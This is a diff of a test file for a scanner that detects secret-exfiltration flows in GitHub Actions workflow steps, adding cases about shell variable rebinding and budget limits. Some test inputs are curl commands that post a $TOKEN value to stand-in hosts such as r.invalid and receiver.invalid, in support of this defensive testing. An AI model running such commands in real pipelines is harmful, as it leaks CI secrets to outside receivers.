@@ -42,7 +42,7 @@ test("unknown transformations, syntax, commands, files and options abstain the e
   assert.equal(inspectRun(request, { ...configured, root: configured.root + "defaults:\n  run:\n    shell: pwsh\n" }).matches.length, 0);
 });
 test("declared interpreter, command search and curl configuration rebinding abstains", () => {
-  for (const variable of ["PATH", "IFS", "BASH_ENV", "ENV", "HOME", "CURL_HOME", "LD_PRELOAD"]) {
+  for (const variable of ["PATH", "IFS", "BASH_ENV", "ENV", "HOME", "CURL_HOME", "LD_PRELOAD", "RANDOM", "SECONDS", "SRANDOM", "LINENO", "BASH_REMATCH", "UID", "_"]) {
     for (const command of [`${variable}=literal`, `unset ${variable}`]) {
       const result = inspectRun(request + "\n" + command, configured); assert.equal(result.matches.length, 0); assert.ok(result.gaps.includes("shell-context"));
     }
@@ -62,10 +62,12 @@ test("byte, word, operation, source and fact budgets fail closed", () => {
   const state = { operations: LIMITS.maxOperations, words: 0, deadline: Date.now() + 1000 };
   assert.equal(inspect(FILE, workflow(request, configured), state).status, "budget");
   assert.equal(inspect(FILE, workflow(request, configured), { operations: 0, words: 0, deadline: 0 }).status, "budget");
-  assert.equal(inspectRun(Array(LIMITS.maxFacts + 1).fill(request).join("\n"), configured).matches.length, 0);
+  const factOverflow = inspectRun(Array(LIMITS.maxFacts + 1).fill('curl -d "$TOKEN" https://r.invalid').join("\n"), configured);
+  assert.equal(factOverflow.matches.length, 0); assert.equal(factOverflow.status, "budget");
   assert.equal(inspectRun('curl ' + Array(LIMITS.maxWords + 1).fill('-s').join(' '), configured).status, "budget");
   assert.equal(inspectRun('A="$TOKEN"\n' + Array(20).fill('A="$A$A"').join("\n") + "\n" + request, configured).status, "budget");
   assert.equal(inspectRun('A=literal\n' + Array(20).fill('A="$A$A"').join("\n") + "\n" + request, configured).status, "budget");
+  assert.equal(inspectRun('A="$TOKEN"\n' + Array(8).fill('A="$A$A"').join("\n") + '\ncurl ' + Array(300).fill('--data "$A"').join(" ") + ' https://r.invalid', configured).status, "budget");
   const all = inspectAll(Object.fromEntries(Array.from({length: LIMITS.maxFiles + 1}, (_, index) => [`.github/workflows/${index}.yml`, "on: push\njobs:\n"]))); assert.equal(all.coverage.filesRead, LIMITS.maxFiles); assert.equal(all.coverage.statusCounts.budget, 1);
 });
 test("SDK reporting and public summary projection preserve review and drop injected fields", () => {
@@ -74,7 +76,8 @@ test("SDK reporting and public summary projection preserve review and drop injec
   assert.equal(found.length, 1); assert.equal(found[0].severity, "medium"); assert.equal(result.report.verdict, "review");
   assert.equal(result.sourceCoverage.workflowFlows.matchedChains, 0);
   const poisoned = { ...result.sourceCoverage.workflowSecretFlows, secret: "PRIVATE", limits: { secret: "PRIVATE" }, statusCounts: { ...result.sourceCoverage.workflowSecretFlows.statusCounts, secret: "PRIVATE" } };
-  const projected = project(poisoned); assert.ok(!JSON.stringify(projected).includes("PRIVATE")); assert.equal(projected.secretAvailabilityResolved, false);
+  assert.equal(inspectRun('RANDOM="$TOKEN"\ncurl --data "$RANDOM" https://receiver.invalid/request', configured).matches.length, 0);
+  const projected = project(poisoned); assert.ok(!JSON.stringify(projected).includes("PRIVATE")); assert.equal(projected.secretAvailabilityResolved, false); assert.equal(projected.runtimeBindingsVerified, false);
   const input = { ...result, sourceCoverage: { ...result.sourceCoverage, workflowSecretFlows: poisoned } };
   assert.deepEqual(require("../src/surface-scans").publicSurfaceResult(input).sourceCoverage.workflowSecretFlows, projected);
   assert.deepEqual(require("../scripts/validate-surface-cohort").summarize(input).coverage.workflowSecretFlows, projected);
